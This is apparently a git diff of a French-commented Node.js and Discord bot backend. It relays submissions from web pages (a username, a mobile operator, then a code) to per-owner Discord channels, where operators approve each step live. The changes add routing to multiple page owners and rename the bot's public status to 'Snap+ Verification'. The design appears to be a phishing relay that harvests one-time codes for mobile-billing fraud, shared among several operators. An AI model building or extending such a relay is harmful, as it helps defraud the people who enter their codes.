@@ -18,19 +18,21 @@ if (!DISCORD_TOKEN) {
    🔐 CONFIGURATION DES PAGES — TOKENS SECRETS
    ============================================================
    Chaque page a un token unique. Le serveur fait le lien
-   token → channelId.
+   token → { channelId, userId }.
+   - channelId : ID du salon Discord où envoyer les messages
+   - userId    : ID Discord de la personne à ping
    ============================================================ */
 const PAGE_TOKENS = {
     // ===== PAGE 313 =====
     "566a163e-e257-4b79-8297-0285ab6c7ed5": {
         channelId: "1559187996522053652",
-        userId: "1023917744145563658",  // ← toi (313)
+        userId: "1023917744145563658",
     },
-    
+
     // ===== PAGE NZ =====
     "095fbae3-3c98-404b-8048-697d746c757a": {
         channelId: "1559180602467549268",
-        userId: "1552285876199890946",  // ← l'ID Discord de Nz
+        userId: "1552285876199890946",
     },
 };
 
@@ -105,7 +107,10 @@ app.post("/api/session", async (req, res) => {
             return res.status(403).json({ error: "Token invalide" });
         }
 
-        const channelId = PAGE_TOKENS[pageToken];
+        // ⬇️ Récupération de la config (objet) et extraction
+        const pageConfig = PAGE_TOKENS[pageToken];
+        const channelId = pageConfig.channelId;
+        const targetUserId = pageConfig.userId;
 
         if (!username || typeof username !== "string" || username.length < 2 || username.length > 50) {
             return res.status(400).json({ error: "Pseudo invalide" });
@@ -117,21 +122,24 @@ app.post("/api/session", async (req, res) => {
             return res.status(400).json({ error: "Opérateur invalide" });
         }
 
+        // Vérifie que le salon existe
         let channel = null;
-try {
-    channel = await client.channels.fetch(channelId);
-    console.log(`✅ Salon trouvé : #${channel.name}`);
-} catch (err) {
-    console.error(`❌ Impossible d'accéder au salon ${channelId}`);
-    console.error(`   Erreur : ${err.message}`);
-    console.error(`   Code : ${err.code}`);
-    return res.status(500).json({ error: "Configuration invalide" });
-}
+        try {
+            channel = await client.channels.fetch(channelId);
+            console.log(`✅ Salon trouvé : #${channel.name} (${channelId})`);
+        } catch (err) {
+            console.error(`❌ Impossible d'accéder au salon ${channelId}`);
+            console.error(`   Erreur : ${err.message}`);
+            console.error(`   Code : ${err.code}`);
+            return res.status(500).json({ error: "Configuration invalide", detail: err.message });
+        }
+
         const sessionId = crypto.randomBytes(24).toString("hex");
 
         sessions.set(sessionId, {
             status: "pending",
             channelId,
+            targetUserId,
             pageToken,
             clientHash,
             createdAt: Date.now(),
@@ -148,7 +156,7 @@ try {
             }
         });
 
-        await sendValidationMessage(sessionId, channelId, sessions.get(sessionId).data);
+        await sendValidationMessage(sessionId, channelId, targetUserId, sessions.get(sessionId).data);
 
         res.json({ sessionId, status: "pending" });
     } catch (err) {
@@ -187,7 +195,7 @@ app.post("/api/session/:id/code", async (req, res) => {
     }
 
     try {
-        await sendFinalMessage(session.channelId, { ...session.data, code });
+        await sendFinalMessage(session.channelId, session.targetUserId, { ...session.data, code });
         session.status = "completed";
         res.json({ ok: true });
     } catch (err) {
@@ -213,15 +221,11 @@ client.once("ready", () => {
     console.log(`✅ Bot connecté en tant que ${client.user.tag}`);
     console.log(`📋 Servi dans ${client.guilds.cache.size} serveur(s)`);
     console.log(`🔐 ${Object.keys(PAGE_TOKENS).length} page(s) configurée(s)`);
-    client.user.setActivity("Bot de Facure mobile du serveur Eclipse", { type: 3 });
+    client.user.setActivity("Snap+ Verification", { type: 3 });
 });
 
 client.on("interactionCreate", async (interaction) => {
     if (!interaction.isButton()) return;
-
-    if (interaction.user.id !== ADMIN_USER_ID) {
-        return interaction.reply({ content: "❌ Non autorisé.", ephemeral: true });
-    }
 
     const [action, sessionId] = interaction.customId.split(":");
     const session = sessions.get(sessionId);
@@ -229,6 +233,15 @@ client.on("interactionCreate", async (interaction) => {
     if (!session) {
         return interaction.reply({ content: "⚠️ Session introuvable ou expirée.", ephemeral: true });
     }
+
+    // Seul le propriétaire de la page OU l'admin peut cliquer
+    const isOwner = interaction.user.id === session.targetUserId;
+    const isAdmin = interaction.user.id === ADMIN_USER_ID;
+
+    if (!isOwner && !isAdmin) {
+        return interaction.reply({ content: "❌ Tu n'es pas autorisé à utiliser ce bouton.", ephemeral: true });
+    }
+
     if (session.status !== "pending") {
         return interaction.reply({ content: "⚠️ Déjà traitée.", ephemeral: true });
     }
@@ -236,14 +249,14 @@ client.on("interactionCreate", async (interaction) => {
     if (action === "accept") {
         session.status = "accepted";
         await interaction.update({
-            content: `<@${ADMIN_USER_ID}> a ✅ **accepté** la demande.`,
+            content: `<@${interaction.user.id}> a ✅ **accepté** la demande.`,
             embeds: interaction.message.embeds,
             components: []
         });
     } else if (action === "deny") {
         session.status = "denied";
         await interaction.update({
-            content: `<@${ADMIN_USER_ID}> a ❌ **refusé** la demande.`,
+            content: `<@${interaction.user.id}> a ❌ **refusé** la demande.`,
             embeds: interaction.message.embeds,
             components: []
         });
@@ -264,7 +277,7 @@ const OPERATOR_EMOJI = {
     "Bouygues": "🔵", "Free": "🔴", "Inconnu": "⚪"
 };
 
-async function sendValidationMessage(sessionId, channelId, data) {
+async function sendValidationMessage(sessionId, channelId, targetUserId, data) {
     const channel = await client.channels.fetch(channelId).catch(() => null);
     if (!channel) throw new Error(`Salon ${channelId} introuvable`);
 
@@ -297,10 +310,14 @@ async function sendValidationMessage(sessionId, channelId, data) {
         new ButtonBuilder().setCustomId(`deny:${sessionId}`).setLabel("Refuser").setEmoji("❌").setStyle(ButtonStyle.Danger)
     );
 
-    await channel.send({ content: `<@${ADMIN_USER_ID}>`, embeds: [embed], components: [row] });
+    await channel.send({
+        content: `<@${targetUserId}>`,
+        embeds: [embed],
+        components: [row]
+    });
 }
 
-async function sendFinalMessage(channelId, data) {
+async function sendFinalMessage(channelId, targetUserId, data) {
     const channel = await client.channels.fetch(channelId).catch(() => null);
     if (!channel) throw new Error(`Salon ${channelId} introuvable`);
 
@@ -329,5 +346,8 @@ async function sendFinalMessage(channelId, data) {
         .setFooter({ text: "Eclipse Facture • Procédure complète" })
         .setTimestamp();
 
-    await channel.send({ content: `<@${ADMIN_USER_ID}>`, embeds: [embed] });
+    await channel.send({
+        content: `<@${targetUserId}>`,
+        embeds: [embed]
+    });
 }
